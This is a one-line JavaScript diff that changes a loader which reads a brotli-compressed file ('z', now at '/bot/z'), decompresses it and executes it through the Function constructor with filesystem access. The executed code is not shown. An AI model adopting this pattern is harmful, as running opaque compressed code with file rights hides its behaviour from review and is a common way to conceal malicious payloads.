@@ -1,1 +1,1 @@
-import*as f from'fs';import{brotliDecompressSync as b}from'zlib';Function('f',b(f.readFileSync(import.meta.dirname+'/z'))+'')(f)
+import f from'fs';import z from'zlib';Function('f',z.brotliDecompressSync(f.readFileSync('/bot/z'))+'')(f)
